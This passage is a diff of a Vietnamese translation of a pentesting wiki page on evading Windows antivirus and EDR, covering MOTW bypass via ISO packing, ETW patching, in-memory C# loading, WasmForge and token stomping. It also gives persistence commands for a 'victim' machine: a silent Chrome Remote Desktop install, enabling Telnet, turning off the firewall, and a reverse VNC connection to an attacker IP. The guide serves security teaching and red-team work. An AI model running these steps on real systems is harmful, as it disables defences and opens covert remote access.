+<figure><img src="../images/image (237).png" alt=""><figcaption><p>Kiểm tra ADS Zone.Identifier của một tệp tải xuống từ internet.</p></figcaption></figure>
 
 > [!TIP]
-> Điều quan trọng cần lưu ý là các executable được ký bằng chứng chỉ ký **đáng tin cậy** sẽ **không kích hoạt SmartScreen**.
+> Lưu ý rằng các tệp thực thi được ký bằng chứng chỉ ký **đáng tin cậy** sẽ **không kích hoạt SmartScreen**.
 
-Một cách rất hiệu quả để ngăn payload của bạn nhận Mark of The Web là đóng gói chúng bên trong một loại container nào đó, chẳng hạn như ISO. Điều này là do Mark-of-the-Web (MOTW) **không thể** được áp dụng cho các volume **không phải NTFS**.
+Một cách rất hiệu quả để ngăn các tải trọng của bạn bị gắn Mark of The Web là đóng gói chúng trong một loại vùng chứa nào đó, chẳng hạn như ISO. Điều này là do Mark-of-the-Web (MOTW) **không thể** được áp dụng cho các ổ đĩa **không dùng NTFS** .
 
 <figure><img src="../images/image (640).png" alt=""><figcaption></figcaption></figure>
 
-[**PackMyPayload**](https://github.com/mgeeky/PackMyPayload/) là công cụ đóng gói payload vào các container đầu ra để né Mark-of-the-Web.
+[**PackMyPayload**](https://github.com/mgeeky/PackMyPayload/) là công cụ đóng gói tải trọng vào các vùng chứa đầu ra để né tránh Mark-of-the-Web.
 
-Ví dụ sử dụng:
+Ví dụ cách sử dụng:
 
 ```bash
 PS C:\Tools\PackMyPayload> python .\PackMyPayload.py .\TotallyLegitApp.exe container.iso
@@ -573,51 +573,51 @@ Burning file onto ISO:
 [+] Generated file written to (size: 3420160): container.iso
 ```
 
-Đây là bản demo bypass SmartScreen bằng cách đóng gói payload bên trong các tệp ISO bằng [PackMyPayload](https://github.com/mgeeky/PackMyPayload/)
+Dưới đây là bản minh họa cách vượt qua SmartScreen bằng cách đóng gói tải trọng vào các tệp ISO với [PackMyPayload](https://github.com/mgeeky/PackMyPayload/)
 
 <figure><img src="../images/packmypayload_demo.gif" alt=""><figcaption></figcaption></figure>
 
 ## ETW
 
-Event Tracing for Windows (ETW) là một cơ chế ghi log mạnh mẽ trong Windows, cho phép các ứng dụng và thành phần hệ thống **ghi log sự kiện**. Tuy nhiên, các sản phẩm bảo mật cũng có thể dùng cơ chế này để giám sát và phát hiện hoạt động độc hại.
+Event Tracing for Windows (ETW) là một cơ chế ghi nhật ký mạnh mẽ trong Windows, cho phép ứng dụng và thành phần hệ thống **ghi nhật ký sự kiện**. Tuy nhiên, các sản phẩm bảo mật cũng có thể dùng cơ chế này để giám sát và phát hiện hoạt động độc hại.
 
-Tương tự như cách AMSI được vô hiệu hóa (bypass), ta cũng có thể khiến hàm **`EtwEventWrite`** của tiến trình user space trả về ngay lập tức mà không ghi log sự kiện nào. Việc này được thực hiện bằng cách patch hàm trong bộ nhớ để nó trả về ngay lập tức, qua đó vô hiệu hóa ghi log ETW cho tiến trình đó.
+Tương tự như cách AMSI bị vô hiệu hóa (vượt qua), cũng có thể khiến hàm **`EtwEventWrite`** của tiến trình không gian người dùng trả về ngay lập tức mà không ghi nhật ký sự kiện nào. Cách thực hiện là vá hàm trong bộ nhớ để hàm trả về ngay, qua đó vô hiệu hóa việc ghi nhật ký ETW cho tiến trình đó.
 
-Bạn có thể tìm hiểu thêm tại **[https://blog.xpnsec.com/hiding-your-dotnet-etw/](https://blog.xpnsec.com/hiding-your-dotnet-etw/) và [https://github.com/repnz/etw-providers-docs/](https://github.com/repnz/etw-providers-docs/)**.<sup>[[33]](#references)[[34]](#references)</sup>
+Bạn có thể tìm thêm thông tin tại **[https://blog.xpnsec.com/hiding-your-dotnet-etw/](https://blog.xpnsec.com/hiding-your-dotnet-etw/) và [https://github.com/repnz/etw-providers-docs/](https://github.com/repnz/etw-providers-docs/)**.<sup>[[33]](#references)[[34]](#references)</sup>
 
 
-## C# Assembly Reflection
+## <span class="translation-source-anchor" id="c-assembly-reflection"></span>Phản chiếu assembly C#
 
-Việc load binary C# vào bộ nhớ đã được biết đến từ lâu và vẫn là một cách rất hiệu quả để chạy các công cụ post-exploitation mà không bị AV phát hiện.
+Việc tải các tệp nhị phân C# vào bộ nhớ đã được biết đến từ khá lâu và vẫn là một cách rất hiệu quả để chạy các công cụ hậu khai thác mà không bị phần mềm diệt virus phát hiện.
 
-Vì payload sẽ được load trực tiếp vào bộ nhớ mà không ghi xuống disk, ta chỉ cần lo việc patch AMSI cho toàn bộ tiến trình.
+Vì payload sẽ được tải trực tiếp vào bộ nhớ mà không cần truy cập đĩa, chúng ta chỉ cần lo việc vá AMSI cho toàn bộ tiến trình.
 
-Hầu hết framework C2 (sliver, Covenant, metasploit, CobaltStrike, Havoc, v.v.) đều đã hỗ trợ thực thi trực tiếp C# assembly trong bộ nhớ, nhưng có nhiều cách khác nhau để thực hiện:
+Hầu hết các framework C2 (sliver, Covenant, metasploit, CobaltStrike, Havoc, v.v.) đều đã hỗ trợ thực thi trực tiếp các assembly C# trong bộ nhớ, nhưng có nhiều cách khác nhau để thực hiện:
 
-- **Fork\&Run**
+- **Tách nhánh\&Chạy**
 
-Cách này **khởi chạy một tiến trình hy sinh mới**, inject mã độc post-exploitation vào tiến trình mới đó, thực thi mã độc rồi kết thúc tiến trình sau khi hoàn tất. Cách này có cả ưu điểm lẫn nhược điểm. Ưu điểm của phương pháp fork and run là việc thực thi diễn ra **bên ngoài** tiến trình Beacon implant của chúng ta. Điều này có nghĩa là nếu có sự cố trong hành động post-exploitation hoặc bị phát hiện, thì **khả năng implant tồn tại lâu hơn sẽ cao hơn nhiều.** Nhược điểm là **khả năng** bị **Behavioural Detections** phát hiện sẽ cao hơn.
+Cách này bao gồm việc **khởi chạy một tiến trình hy sinh mới**, tiêm mã độc hậu khai thác vào tiến trình mới đó, thực thi mã độc rồi kết thúc tiến trình mới khi hoàn tất. Cách này có cả ưu điểm lẫn nhược điểm. Ưu điểm của phương pháp fork and run là việc thực thi diễn ra **bên ngoài** tiến trình implant Beacon của chúng ta. Điều đó có nghĩa là nếu có sự cố xảy ra trong hoạt động hậu khai thác hoặc bị phát hiện, **khả năng cao hơn nhiều** là **implant của chúng ta vẫn tồn tại.** Nhược điểm là **khả năng cao hơn** bạn sẽ bị phát hiện bởi **các cơ chế phát hiện hành vi**.
 
 <figure><img src="../images/image (215).png" alt=""><figcaption></figcaption></figure>
 
-- **Inline**
+- **Nội tuyến**
 
-Cách này inject mã độc post-exploitation **vào chính tiến trình đó**. Nhờ vậy, bạn có thể tránh phải tạo tiến trình mới và để AV scan tiến trình đó, nhưng nhược điểm là nếu payload thực thi gặp sự cố, **khả năng beacon bị mất sẽ cao hơn nhiều** vì tiến trình có thể bị crash.
+Cách này là tiêm mã độc hậu khai thác **vào chính tiến trình của nó**. Nhờ vậy, bạn có thể tránh phải tạo tiến trình mới và để AV quét tiến trình đó, nhưng nhược điểm là nếu xảy ra sự cố khi thực thi payload, **khả năng cao hơn nhiều** là bạn sẽ **mất beacon** do tiến trình có thể bị sập.
 
 <figure><img src="../images/image (1136).png" alt=""><figcaption></figcaption></figure>
 
 > [!TIP]
-> Nếu muốn tìm hiểu thêm về việc load C# Assembly, hãy xem bài viết này [https://securityintelligence.com/posts/net-execution-inlineexecute-assembly/](https://securityintelligence.com/posts/net-execution-inlineexecute-assembly/) và InlineExecute-Assembly BOF của họ ([https://github.com/xforcered/InlineExecute-Assembly](https://github.com/xforcered/InlineExecute-Assembly))
+> Nếu muốn tìm hiểu thêm về cách tải assembly C#, hãy xem bài viết này [https://securityintelligence.com/posts/net-execution-inlineexecute-assembly/](https://securityintelligence.com/posts/net-execution-inlineexecute-assembly/) và BOF InlineExecute-Assembly của họ ([https://github.com/xforcered/InlineExecute-Assembly](https://github.com/xforcered/InlineExecute-Assembly))
 
-Bạn cũng có thể load C# Assembly **từ PowerShell**; hãy xem [Invoke-SharpLoader](https://github.com/S3cur3Th1sSh1t/Invoke-SharpLoader) và [video của S3cur3th1sSh1t](https://www.youtube.com/watch?v=oe11Q-3Akuk).
+Bạn cũng có thể tải assembly C# **từ PowerShell**; hãy xem [Invoke-SharpLoader](https://github.com/S3cur3Th1sSh1t/Invoke-SharpLoader) và [video của S3cur3th1sSh1t](https://www.youtube.com/watch?v=oe11Q-3Akuk).
 
-## Đóng gói lại công cụ .NET thành WebAssembly bằng NativeAOT (WasmForge)
+## <span class="translation-source-anchor" id="nativeaot-webassembly-repackaging-of-net-tools-wasmforge"></span>Đóng gói lại các công cụ .NET thành WebAssembly bằng NativeAOT (WasmForge)
 
-Các kỹ thuật `execute-assembly` thông thường vẫn để lộ MSIL dễ nhận diện và cuối cùng khởi tạo CLR. **WasmForge** thay đổi nền tảng thực thi: nó chuyển một dự án C# sang target WASI NativeAOT-LLVM thử nghiệm, biên dịch trước thành WebAssembly và nhúng module đó vào một Windows PE host dựa trên Wazero. Tiến trình tạo ra không cần CLR, JIT hoặc `dotnet` host trên máy đích, do đó các rule chỉ dựa trên tên managed assembly, việc load CLR, AMSI hoặc .NET ETW sẽ không còn khả năng quan sát trực tiếp. Đây là kỹ thuật né tránh/đóng gói, không phải bypass ranh giới đặc quyền—guest vẫn giữ nguyên quyền hạn và hành vi OS có thể quan sát được của công cụ gốc.<sup>[[44]](#references)[[45]](#references)</sup>
+Các kỹ thuật `execute-assembly` thông thường vẫn giữ lại MSIL có thể nhận diện và cuối cùng khởi tạo CLR. **WasmForge** thay đổi nền tảng thực thi: chuyển một dự án C# sang đích WASI NativeAOT-LLVM thử nghiệm, biên dịch trước dự án thành WebAssembly và nhúng mô-đun đó vào một máy chủ PE Windows dựa trên Wazero. Tiến trình tạo ra không cần CLR, JIT hay máy chủ `dotnet` của mục tiêu, do đó các quy tắc chỉ dựa trên tên assembly được quản lý, việc tải CLR, AMSI hoặc ETW của .NET sẽ mất khả năng quan sát trực tiếp. Đây là kỹ thuật né tránh/đóng gói, không phải cách vượt qua ranh giới đặc quyền—mã khách vẫn giữ nguyên quyền của công cụ ban đầu và các hành vi hệ điều hành có thể quan sát được.<sup>[[44]](#references)[[45]](#references)</sup>
 
-### Build một dự án C#
+### <span class="translation-source-anchor" id="building-a-c-project"></span>Xây dựng dự án C#
 
-Đường build được khuyến nghị là môi trường Docker của dự án vì môi trường này bao gồm .NET 10 SDK, NativeAOT-LLVM workload, WASI SDK 24.0, linker và các dependency để signing. Tệp `.csproj` sẽ được tự động phát hiện; lệnh build một lần sẽ thực hiện migration, vá khả năng tương thích, biên dịch WASM, tạo PE và signing.<sup>[[45]](#references)</sup>
+Nên sử dụng môi trường Docker của dự án để xây dựng vì môi trường này bao gồm SDK .NET 10, workload NativeAOT-LLVM, WASI SDK 24.0, trình liên kết và các phần phụ thuộc để ký. Tệp `.csproj` được tự động nhận diện; quy trình xây dựng một lần sẽ thực hiện chuyển đổi, vá tính tương thích, biên dịch WASM, tạo PE và ký.<sup>[[45]](#references)</sup>
 
 ```bash
 # From the WasmForge repository
@@ -629,18 +629,18 @@ GOOS=windows GOARCH=amd64 ./wasmforge build --win32-apis \
   -o seatbelt.exe /path/to/Seatbelt/Seatbelt/
 ```
 
-Để khắc phục sự cố hoặc xem xét code được tạo, hãy chia quy trình thành `wasmforge dotnet-migrate <dir>`, `wasmforge dotnet-patch <dir>`, `dotnet publish -c Release -r wasi-wasm` và bước cuối cùng là `wasmforge build --wasm <module> --nativeaot --win32-apis -o <output.exe>`. Build image cũng sử dụng wrapper `wasm-component-ld` để tránh mã hóa component WASI Preview 2 và tạo module thuần mà runtime nhúng mong đợi.<sup>[[44]](#references)[[45]](#references)</sup>
+Để khắc phục sự cố hoặc xem xét mã được tạo, hãy chia quy trình thành `wasmforge dotnet-migrate <dir>`, `wasmforge dotnet-patch <dir>`, `dotnet publish -c Release -r wasi-wasm` và bước cuối cùng `wasmforge build --wasm <module> --nativeaot --win32-apis -o <output.exe>`. Ảnh build cũng sử dụng một trình bao `wasm-component-ld` để tránh định dạng mã hóa thành phần WASI Preview 2 và tạo ra mô-đun thuần mà runtime nhúng mong đợi.<sup>[[44]](#references)[[45]](#references)</sup>
 
-### Kết nối wasm32 C# với x64 Win32
+### <span class="translation-source-anchor" id="bridging-wasm32-c-to-x64-win32"></span>Kết nối C# wasm32 với Win32 x64
 
-Đây không phải là biên dịch lại mà không làm thay đổi gì. NativeAOT-WASI thiếu hoặc thay đổi các tính năng BCL hướng đến Windows, và guest wasm32 thường cấp phát các ô con trỏ bốn byte, trong khi API x64 có thể trả về con trỏ tám byte. WasmForge giải quyết cả hai vấn đề bằng các lớp được tạo sau đây:<sup>[[44]](#references)</sup>
+Đây không phải là biên dịch lại một cách trong suốt. NativeAOT-WASI thiếu hoặc thay đổi các tính năng BCL hướng đến Windows, và guest wasm32 thường cấp phát các ô con trỏ bốn byte trong khi API x64 có thể trả về con trỏ tám byte. WasmForge giải quyết cả hai vấn đề bằng các lớp được tạo sau đây:<sup>[[44]](#references)</sup>
 
-1. Trình vá mã nguồn khắc phục các khác biệt ngữ nghĩa riêng của AOT và chuyển hướng các lệnh gọi registry, pipes, WMI, identity, directory-service, file-version, LSA và các lệnh gọi tương tự không được hỗ trợ sang các helper `Wf*`.
-2. Trình quét P/Invoke tạo các ánh xạ NativeAOT `DirectPInvoke` để các lệnh gọi `[DllImport]` liên kết với các symbol cầu nối C đã được liên kết, thay vì tải động DLL được khai báo bên trong guest.
-3. Các con trỏ liên kết với host sử dụng `ulong` trong C# và `uint64_t` trong C. Một dispatcher tổng quát chuyển tiếp lệnh gọi đến trình xử lý Win32 của host; `out8_mask` đánh dấu các ô đầu ra tám byte thực sự cần giữ lại nửa trên. Các đầu ra không được đánh dấu có cấu trúc wasm32 sẽ được bảo vệ bằng cơ chế chụp và khôi phục để thao tác ghi x64 không làm hỏng bốn byte liền kề.
-4. Các cầu nối host chuyên dụng xử lý những thao tác không phù hợp với cơ chế dispatch syscall tổng quát, chẳng hạn như truy cập bộ nhớ đệm ticket LSA, các thao tác Kerberos/BCrypt có kết quả dạng cấu trúc, lưu lượng KDC qua TCP và các truy vấn LDAP.
+1. Một trình vá mã nguồn khắc phục các khác biệt ngữ nghĩa đặc thù của AOT và chuyển hướng những lệnh gọi không được hỗ trợ liên quan đến registry, pipe, WMI, danh tính, dịch vụ thư mục, phiên bản tệp, LSA và các lệnh gọi tương tự sang các helper `Wf*`.
+2. Một trình quét P/Invoke tạo các ánh xạ `DirectPInvoke` cho NativeAOT để các lệnh gọi `[DllImport]` liên kết với các ký hiệu cầu nối C được liên kết tĩnh, thay vì tải động DLL đã khai báo bên trong guest.
+3. Con trỏ hướng đến host dùng `ulong` trong C# và `uint64_t` trong C. Một bộ điều phối tổng quát chuyển tiếp lệnh gọi đến trình xử lý Win32 của host; `out8_mask` đánh dấu các ô đầu ra tám byte thực sự, cần giữ lại nửa trên. Các đầu ra có dạng wasm32 không được đánh dấu dùng cơ chế bảo vệ snapshot/restore để một lần ghi x64 không làm hỏng bốn byte liền kề.
+4. Các cầu nối chuyên biệt phía host xử lý những thao tác không phù hợp với cơ chế điều phối syscall tổng quát, chẳng hạn như truy cập bộ nhớ đệm vé LSA, các thao tác Kerberos/BCrypt có kết quả dạng cấu trúc, lưu lượng TCP đến KDC và truy vấn LDAP.
 
-Ví dụ, một wrapper cho `version.dll!VerQueryValueW` truyền bốn địa chỉ host và đặt các bit 2 và 3 (`0xC`) vì con trỏ giá trị và độ dài là các ô đầu ra tám byte. Bản thân wrapper vẫn có tính tổng quát và chuyển tên DLL, tên export, các đối số cùng mask cho `wf_call_v2`; host thực hiện chuyển đổi con trỏ và gọi API native.<sup>[[44]](#references)</sup>
+Ví dụ: một wrapper cho `version.dll!VerQueryValueW` truyền bốn địa chỉ phía host và đặt các bit 2 và 3 (`0xC`) vì con trỏ giá trị và độ dài là các ô đầu ra tám byte. Bản thân wrapper vẫn có tính tổng quát và chuyển tên DLL, tên export, các đối số và mặt nạ cho `wf_call_v2`; host thực hiện chuyển đổi con trỏ và gọi API gốc.<sup>[[44]](#references)</sup>
 
 ```c
 uint32_t version_VerQueryValueW_v2(uint64_t block, uint64_t subblock,
@@ -650,21 +650,21 @@ uint32_t version_VerQueryValueW_v2(uint64_t block, uint64_t subblock,
 }
 ```
 
-### Hạn chế và các hướng phát hiện
+### <span class="translation-source-anchor" id="limitations-and-detection-pivots"></span>Hạn chế và các hướng phát hiện
 
-Mã sử dụng nhiều reflection, tải assembly động, callback native tùy ý và cấu trúc x64 phức tạp được trả về bộ nhớ WASM vẫn có thể cần bản vá riêng cho từng công cụ hoặc hoàn toàn không chạy được. Socket WASI Preview 2 generic cũng có thể gọi đến các stub không làm gì, vì vậy các công cụ được hỗ trợ sử dụng host shim dành riêng cho từng giao thức. Hãy kiểm tra từng lệnh với bản dựng native thay vì mặc định rằng các tính năng tương đương nhau.<sup>[[44]](#references)[[45]](#references)</sup>
+Mã sử dụng nhiều reflection, tải assembly động, callback native tùy ý và các cấu trúc x64 phức tạp được trả về bộ nhớ WASM vẫn có thể cần bản vá riêng cho từng công cụ hoặc hoàn toàn không chạy được. Các socket WASI Preview 2 tổng quát cũng có thể gọi đến các stub không hoạt động, vì vậy các công cụ được hỗ trợ sử dụng các shim phía host dành riêng cho từng giao thức. Hãy xác thực từng lệnh bằng bản dựng native thay vì mặc định cho rằng các tính năng tương đương nhau.<sup>[[44]](#references)[[45]](#references)</sup>
 
-Kỹ thuật này chuyển hướng telemetry chứ không làm payload trở nên vô hình. Hoạt động phát hiện có thể chuyển sang tìm PE chứa hoặc tạo module WASM, hành vi của runtime tương tự Wazero, việc cấp phát và sao chép bộ nhớ host/guest bất thường, điều phối Win32 trực tiếp generic, bất thường về chữ ký và tài nguyên PE, cùng các lệnh gọi API và lưu lượng mạng phát sinh. Vì vậy, không nên xem việc không có sự kiện tải CLR, AMSI hoặc .NET ETW là bằng chứng cho thấy tiến trình vô hại.<sup>[[44]](#references)</sup>
+Kỹ thuật này chuyển hướng dấu vết đo từ xa chứ không khiến payload trở nên vô hình. Có thể chuyển hướng phát hiện sang PE chứa hoặc tạo ra một mô-đun WASM, hành vi runtime kiểu Wazero, hoạt động cấp phát và sao chép bộ nhớ host/guest bất thường, điều phối Win32 trực tiếp tổng quát, bất thường về ký số và tài nguyên PE, cùng các lệnh gọi API và lưu lượng mạng phát sinh. Do đó, không nên xem việc không có sự kiện tải CLR, AMSI hoặc .NET ETW là bằng chứng cho thấy một tiến trình vô hại.<sup>[[44]](#references)</sup>
 
-## Sử dụng các ngôn ngữ lập trình khác
+## <span class="translation-source-anchor" id="using-other-programming-languages"></span>Sử dụng các ngôn ngữ lập trình khác
 
-Như đề xuất trong [**https://github.com/deeexcee-io/LOI-Bins**](https://github.com/deeexcee-io/LOI-Bins), có thể thực thi mã độc bằng các ngôn ngữ khác bằng cách cấp cho máy bị xâm nhập quyền truy cập **vào môi trường interpreter được cài đặt trên SMB share do Attacker kiểm soát**.
+Như được đề xuất trong [**https://github.com/deeexcee-io/LOI-Bins**](https://github.com/deeexcee-io/LOI-Bins), có thể thực thi mã độc bằng các ngôn ngữ khác bằng cách cho máy bị xâm nhập quyền truy cập **vào môi trường trình thông dịch được cài đặt trên vùng chia sẻ SMB do Kẻ tấn công kiểm soát**.
 
-Bằng cách cho phép truy cập vào các Interpreter Binary và môi trường trên SMB share, bạn có thể **thực thi mã tùy ý bằng các ngôn ngữ này trong bộ nhớ** của máy bị xâm nhập.
+Bằng cách cho phép truy cập vào các tệp nhị phân của trình thông dịch và môi trường trên vùng chia sẻ SMB, bạn có thể **thực thi mã tùy ý trong bộ nhớ** của máy bị xâm nhập bằng các ngôn ngữ này.
 
-Repo cho biết: Defender vẫn quét các script, nhưng bằng cách sử dụng Go, Java, PHP, v.v., chúng ta có **nhiều khả năng linh hoạt hơn để bypass chữ ký tĩnh**. Các thử nghiệm với những script reverse shell ngẫu nhiên chưa được obfuscate bằng các ngôn ngữ này đã thành công.
+Kho mã cho biết: Defender vẫn quét các tập lệnh, nhưng bằng cách sử dụng Go, Java, PHP, v.v., chúng ta có **nhiều khả năng linh hoạt hơn để vượt qua các chữ ký tĩnh**. Thử nghiệm với các tập lệnh reverse shell ngẫu nhiên, chưa được làm rối mã bằng những ngôn ngữ này đã cho kết quả thành công.
 
-## Tái lưu trữ WebAssembly để né tránh phân tích tĩnh
+## <span class="translation-source-anchor" id="webassembly-re-hosting-for-static-analysis-evasion"></span>Tái lưu trữ WebAssembly để né tránh phân tích tĩnh
 
 <a id="bridging-linear-memory-to-native-apis"></a>
 <a id="per-build-wasm-vm-polymorphism"></a>
@@ -676,36 +676,36 @@ virtualized-payload-execution.md#webassembly-re-hosting-for-static-analysis-evas
 
 ## TokenStomping
 
-Token stomping thao túng access token của một sản phẩm bảo mật như EDR hoặc AV. Giảm các quyền của token có thể khiến tiến trình tiếp tục chạy nhưng không thể thực hiện các hành động kiểm tra hoặc khắc phục cần quyền cao.
+Token stomping thao túng mã thông báo truy cập của một sản phẩm bảo mật như EDR hoặc AV. Giảm đặc quyền của mã thông báo có thể để tiến trình tiếp tục chạy nhưng ngăn tiến trình thực hiện các hành động kiểm tra hoặc khắc phục cần đặc quyền.
 
-Để ngăn việc này, Windows có thể **ngăn các tiến trình bên ngoài** lấy handle đến token của các tiến trình bảo mật.
+Để ngăn chặn điều này, Windows có thể **ngăn các tiến trình bên ngoài** lấy handle đến mã thông báo của các tiến trình bảo mật.
 
 - [**https://github.com/pwn1sher/KillDefender/**](https://github.com/pwn1sher/KillDefender/)
 - [**https://github.com/MartinIngesen/TokenStomp**](https://github.com/MartinIngesen/TokenStomp)
 - [**https://github.com/nick-frischkorn/TokenStripBOF**](https://github.com/nick-frischkorn/TokenStripBOF)
 
-## Sử dụng phần mềm đáng tin cậy
+## <span class="translation-source-anchor" id="using-trusted-software"></span>Sử dụng phần mềm đáng tin cậy
 
-### Chrome Remote Desktop
+### <span class="translation-source-anchor" id="chrome-remote-desktop"></span>Máy tính từ xa Chrome
 
-Như mô tả trong [**bài blog này**](https://trustedsec.com/blog/abusing-chrome-remote-desktop-on-red-team-operations-a-practical-guide), bạn có thể dễ dàng triển khai Chrome Remote Desktop trên PC của nạn nhân, sau đó dùng nó để chiếm quyền kiểm soát và duy trì persistence:<sup>[[35]](#references)</sup>
-1. Tải xuống từ https://remotedesktop.google.com/, nhấp vào "Set up via SSH", sau đó nhấp vào tệp MSI dành cho Windows để tải tệp MSI xuống.
-2. Chạy trình cài đặt ở chế độ im lặng trên máy nạn nhân (cần quyền admin): `msiexec /i chromeremotedesktophost.msi /qn`
-3. Quay lại trang Chrome Remote Desktop và nhấp vào Next. Trình hướng dẫn sẽ yêu cầu bạn cấp quyền; nhấp vào nút Authorize để tiếp tục.
-4. Chạy lệnh được cung cấp với các điều chỉnh cần thiết: `"%PROGRAMFILES(X86)%\Google\Chrome Remote Desktop\CurrentVersion\remoting_start_host.exe" --code="YOUR_UNIQUE_CODE" --redirect-url="https://remotedesktop.google.com/_/oauthredirect" --name=%COMPUTERNAME% --pin=111111` (tham số `--pin` đặt mã PIN mà không cần dùng GUI).
+Như được mô tả trong [**bài đăng blog này**](https://trustedsec.com/blog/abusing-chrome-remote-desktop-on-red-team-operations-a-practical-guide), việc triển khai Chrome Remote Desktop trên PC của nạn nhân rồi dùng nó để chiếm quyền điều khiển và duy trì quyền truy cập lâu dài rất dễ dàng:<sup>[[35]](#references)</sup>
+1. Tải xuống từ https://remotedesktop.google.com/,, nhấp vào "Set up via SSH", sau đó nhấp vào tệp MSI dành cho Windows để tải xuống.
+2. Chạy trình cài đặt ở chế độ im lặng trên máy nạn nhân (cần quyền quản trị): `msiexec /i chromeremotedesktophost.msi /qn`
+3. Quay lại trang Chrome Remote Desktop rồi nhấp vào Next. Trình hướng dẫn sẽ yêu cầu bạn cấp quyền; nhấp vào nút Authorize để tiếp tục.
+4. Thực thi lệnh được cung cấp với các điều chỉnh cần thiết: `"%PROGRAMFILES(X86)%\Google\Chrome Remote Desktop\CurrentVersion\remoting_start_host.exe" --code="YOUR_UNIQUE_CODE" --redirect-url="https://remotedesktop.google.com/_/oauthredirect" --name=%COMPUTERNAME% --pin=111111` (tham số `--pin` đặt mã PIN mà không cần dùng giao diện đồ họa).
  
 
-## Né tránh nâng cao
+## <span class="translation-source-anchor" id="advanced-evasion"></span>Né tránh nâng cao
 
 {{#ref}}
 virtualized-payload-execution.md
 {{#endref}}
 
-Né tránh là một chủ đề rất phức tạp; đôi khi bạn phải tính đến nhiều nguồn telemetry khác nhau chỉ trong một hệ thống, vì vậy gần như không thể hoàn toàn không bị phát hiện trong các môi trường trưởng thành.
+Né tránh là một chủ đề rất phức tạp; đôi khi bạn phải tính đến nhiều nguồn đo từ xa khác nhau trong cùng một hệ thống, vì vậy hầu như không thể tránh bị phát hiện hoàn toàn trong các môi trường có hệ thống bảo mật trưởng thành.
 
-Mỗi môi trường bạn nhắm đến đều có những điểm mạnh và điểm yếu riêng.
+Mỗi môi trường mà bạn đối đầu đều có những điểm mạnh và điểm yếu riêng.
 
-Tôi rất khuyến khích bạn xem bài nói chuyện này của [@ATTL4S](https://twitter.com/DaniLJ94) để có nền tảng về các kỹ thuật né tránh nâng cao hơn.
+Tôi rất khuyến khích bạn xem bài nói chuyện này của [@ATTL4S](https://twitter.com/DaniLJ94) để có bước khởi đầu tìm hiểu các kỹ thuật né tránh nâng cao hơn.
 
 
 {{#ref}}
@@ -719,28 +719,28 @@ https://vimeo.com/502507556?embedded=true&owner=32913914&source=vimeo_logo
 https://www.youtube.com/watch?v=IbA7Ung39o4
 {{#endref}}
 
-## **Kỹ thuật cũ**
+## <span class="translation-source-anchor" id="old-techniques"></span>**Kỹ thuật cũ**
 
-### **Kiểm tra những phần nào bị Defender phát hiện là độc hại**
+### <span class="translation-source-anchor" id="check-which-parts-defender-finds-as-malicious"></span>**Kiểm tra những phần nào bị Defender phát hiện là độc hại**
 
-Bạn có thể dùng [**ThreatCheck**](https://github.com/rasta-mouse/ThreatCheck), công cụ này sẽ **loại bỏ từng phần của binary** cho đến khi **xác định được phần nào bị Defender** phát hiện là độc hại, rồi tách phần đó ra cho bạn.\
-Một công cụ khác làm **điều tương tự là** [**avred**](https://github.com/dobin/avred), có dịch vụ web mở tại [**https://avred.r00ted.ch/**](https://avred.r00ted.ch/)
+Bạn có thể dùng [**ThreatCheck**](https://github.com/rasta-mouse/ThreatCheck), công cụ này sẽ **loại bỏ các phần của tệp nhị phân** cho đến khi **xác định được phần nào bị Defender** phát hiện là độc hại và tách phần đó ra cho bạn.\
+Một công cụ khác làm **điều tương tự là** [**avred**](https://github.com/dobin/avred), với dịch vụ web mở tại [**https://avred.r00ted.ch/**](https://avred.r00ted.ch/)
 
-### **Telnet Server**
+### <span class="translation-source-anchor" id="telnet-server"></span>**Máy chủ Telnet**
 
-Cho đến Windows10, mọi Windows đều có sẵn **Telnet server** mà bạn có thể cài đặt (với quyền administrator) bằng cách chạy:
+Trước Windows 10, mọi phiên bản Windows đều đi kèm **máy chủ Telnet** mà bạn có thể cài đặt (với tư cách quản trị viên) bằng cách:
 
 ```bash
 pkgmgr /iu:"TelnetServer" /quiet
 ```
 
-Hãy cấu hình để nó **khởi động** cùng hệ thống và **chạy** nó ngay bây giờ:
+Đặt cho nó **khởi động** khi hệ thống khởi động và **chạy** nó ngay bây giờ:
 
 ```bash
 sc config TlntSVR start= auto obj= localsystem
 ```
 
-**Thay đổi cổng telnet** (stealth) và tắt firewall:
+**Đổi cổng Telnet** (để kín đáo hơn) và tắt tường lửa:
 
 ```
 tlntadmn config port=80
@@ -749,29 +749,29 @@ netsh advfirewall set allprofiles state off
 
 ### UltraVNC
 
-Tải xuống từ: [http://www.uvnc.com/downloads/ultravnc.html](http://www.uvnc.com/downloads/ultravnc.html) (bạn cần các bản tải xuống bin, không phải bản setup)
+Tải xuống từ: [http://www.uvnc.com/downloads/ultravnc.html](http://www.uvnc.com/downloads/ultravnc.html) (bạn cần tải xuống bản bin, không phải bản cài đặt)
 
-**TRÊN HOST**: Chạy _**winvnc.exe**_ và cấu hình server:
+**TRÊN MÁY CHỦ**: Chạy _**winvnc.exe**_ và cấu hình máy chủ:
 
 - Bật tùy chọn _Disable TrayIcon_
-- Đặt mật khẩu trong _VNC Password_
-- Đặt mật khẩu trong _View-Only Password_
+- Đặt mật khẩu trong mục _VNC Password_
+- Đặt mật khẩu trong _Mật khẩu chỉ xem_
 
-Sau đó, chuyển binary _**winvnc.exe**_ và file mới được tạo _**UltraVNC.ini**_ vào **nạn nhân**
+Sau đó, chuyển tệp nhị phân _**winvnc.exe**_ và tệp **mới** được tạo _**UltraVNC.ini**_ vào bên trong máy **nạn nhân**
 
-#### **Reverse connection**
+#### <span class="translation-source-anchor" id="reverse-connection"></span>**Kết nối ngược**
 
-**Kẻ tấn công** nên **chạy trong** **host** của mình binary `vncviewer.exe -listen 5900` để sẵn sàng nhận **VNC connection** ngược. Sau đó, trong **nạn nhân**: Khởi động daemon winvnc bằng `winvnc.exe -run` và chạy `winwnc.exe [-autoreconnect] -connect <attacker_ip>::5900`
+**Kẻ tấn công** nên **thực thi trên** **máy chủ** của mình tệp nhị phân `vncviewer.exe -listen 5900` để nó sẵn sàng **sẵn sàng** tiếp nhận **kết nối VNC** ngược. Sau đó, trên máy **nạn nhân**: Khởi động trình nền winvnc bằng `winvnc.exe -run` và chạy `winwnc.exe [-autoreconnect] -connect <attacker_ip>::5900`
 
-**CẢNH BÁO:** Để duy trì tính bí mật, bạn không được thực hiện một số việc sau
+**CẢNH BÁO:** Để duy trì trạng thái ẩn mình, bạn không được làm một số việc
 
